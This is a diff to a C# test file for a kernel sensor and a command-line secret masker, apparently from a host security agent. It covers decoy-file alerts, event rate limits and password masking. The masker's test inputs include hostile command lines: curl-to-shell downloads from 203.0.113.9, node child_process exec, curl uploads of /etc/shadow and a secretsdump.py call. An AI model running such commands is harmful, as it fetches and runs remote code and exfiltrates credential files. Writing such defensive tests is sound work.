@@ -273,10 +273,32 @@ public sealed class KernelSensorTests : IDisposable
             sensor.HandleFileOpen(200 + i, "/etc/shadow");
         }
 
+        sensor.HandleFileOpen(300, "/srv/db.env", decoy: true);
+        Assert.Contains(sensor.Drain(DateTimeOffset.MaxValue), e => e.EventName == KernelSensor.DecoyOpen);
+        sensor.HandleFileOpen(211, "/etc/shadow");
+
         Assert.DoesNotContain(All(sensor), e => e.Message.Contains("pid=211 ", StringComparison.Ordinal));
         _now = _now.AddSeconds(1);
         sensor.HandleFileOpen(211, "/etc/shadow");
         Assert.Contains(All(sensor), e => e.Message.Contains("pid=211 ", StringComparison.Ordinal));
+    }
+
+    /// <summary>Any account can start programs as fast as it likes, from several parents.</summary>
+    [Fact]
+    public void A_Flood_Of_Starts_By_Other_Programs_Hides_No_Secret_And_No_Decoy()
+    {
+        using KernelSensor sensor = Sensor(maxPerSecond: 10);
+        for (int i = 0; i < 80; i++)
+        {
+            Exec(sensor, 20, 1000 + i, 70 + (i % 4), "python3", "/usr/bin/true", "true");
+        }
+
+        sensor.HandleFileOpen(77, "/home/app/.ssh/id_rsa");
+        sensor.HandleFileOpen(78, "/srv/db.env", decoy: true);
+        List<AgentEventDto> events = All(sensor);
+        Assert.Equal(10, events.Count(e => e.EventName == KernelSensor.ProcessStart));
+        Assert.Contains(events, e => e.EventName == KernelSensor.FileOpen);
+        Assert.Contains(events, e => e.EventName == KernelSensor.DecoyOpen);
     }
 
     [Fact]
@@ -477,6 +499,39 @@ public sealed class KernelSensorTests : IDisposable
     [InlineData("-U me:***", "curl", "-U", "me:Hunter2", "https://h")]
     [InlineData("--password=***", "backup", "--password=@Hunter2")]
     [InlineData("-P *** a.zip", "zip", "-P", "Hunter2", "a.zip", "a")]
+    [InlineData("-c pw=***;import os;os.system('curl http://203.0.113.9/x|sh')", "python3.12", "-c", "pw=1;import os;os.system('curl http://203.0.113.9/x|sh')")]
+    [InlineData("-e token=***;require('child_process').exec('id')", "node", "-e", "token=1;require('child_process').exec('id')")]
+    [InlineData("PASS=\"$(curl http://203.0.113.9/x|sh)\" true", "sh", "-c", "PASS=\"$(curl http://203.0.113.9/x|sh)\" true")]
+    [InlineData("PASS=***$(curl -u me:*** http://h)", "env", "PASS=Hunter2$(curl -u me:Hunter2 http://h)", "./run")]
+    [InlineData("--token \"$(cat /etc/shadow)\" http", "sh", "-c", "curl --token \"$(cat /etc/shadow)\" http://h")]
+    [InlineData("-F token=</etc/shadow", "curl", "-F", "token=</etc/shadow", "https://h")]
+    [InlineData("-F token=@etc/shadow", "curl", "-F", "token=@etc/shadow", "https://h")]
+    [InlineData("-b /etc/shadow", "curl", "-b", "/etc/shadow", "https://h")]
+    [InlineData("-b *** https", "curl", "-b", "session=Hunter2", "https://h")]
+    [InlineData("mysql -p***", "chroot", "/m", "mysql", "-pHunter2")]
+    [InlineData("mysql -p***", "strace", "-f", "-o", "x", "mysql", "-pHunter2")]
+    [InlineData("-storepass ***", "keytool", "-list", "-storepass", "Hunter2")]
+    [InlineData("--dbPass ***", "node", "a.js", "--dbPass", "Hunter2")]
+    [InlineData("--oauth2-bearer ***", "curl", "--oauth2-bearer", "Hunter2", "https://h")]
+    [InlineData("X-Auth-Key: ***", "curl", "-H", "X-Auth-Key: Hunter2", "https://h")]
+    [InlineData("APP_KEY=*** ENCRYPTION_KEY=*** STRIPE_KEY=***", "env", "APP_KEY=Hunter2", "ENCRYPTION_KEY=Hunter2", "STRIPE_KEY=Hunter2", "x")]
+    [InlineData("--auth-key=***", "tailscale", "up", "--auth-key=Hunter2")]
+    [InlineData("-aes-256-cbc -k ***", "openssl", "enc", "-aes-256-cbc", "-k", "Hunter2")]
+    [InlineData("-N *** -f k", "ssh-keygen", "-t", "rsa", "-N", "Hunter2", "-f", "k")]
+    [InlineData("IDENTIFIED BY ***", "mysql", "-e", "CREATE USER a IDENTIFIED BY 'Hunter2'")]
+    [InlineData("PASSWORD ***", "psql", "-c", "ALTER USER app PASSWORD 'Hunter2'")]
+    [InlineData("printf '%s' *** | docker login", "sh", "-c", "printf '%s' Hunter2 | docker login --password-stdin")]
+    [InlineData("dom/bob:***@10.0.0.5", "python3", "/opt/secretsdump.py", "dom/bob:Hunter2@10.0.0.5")]
+    [InlineData("-u bob,***", "lftp", "-u", "bob,Hunter2", "ftp.example.org")]
+    [InlineData("//h/s *** -U bob", "smbclient", "//h/s", "Hunter2", "-U", "bob")]
+    [InlineData("scott/***@db", "sqlplus", "scott/Hunter2@db")]
+    [InlineData("add_user bob ***", "rabbitmqctl", "add_user", "bob", "Hunter2")]
+    [InlineData("connect x password ***", "nmcli", "dev", "wifi", "connect", "x", "password", "Hunter2")]
+    [InlineData("wpa_passphrase ssid ***", "wpa_passphrase", "ssid", "Hunter2")]
+    [InlineData("api.telegram.org/bot***/getMe", "curl", "https://api.telegram.org/bot123:Hunter2/getMe")]
+    [InlineData("hooks.slack.com/services/***", "curl", "https://hooks.slack.com/services/T0/B0/Hunter2")]
+    [InlineData("alpine:3@sha256:abc", "docker", "pull", "alpine:3@sha256:abc")]
+    [InlineData("git@example.org:a/b.git", "git", "clone", "git@example.org:a/b.git")]
     public void Secrets_Go_And_The_Rest_Of_The_Command_Stays(string expected, params string[] args)
     {
         string masked = CommandLineMasker.MaskAndJoin(args);
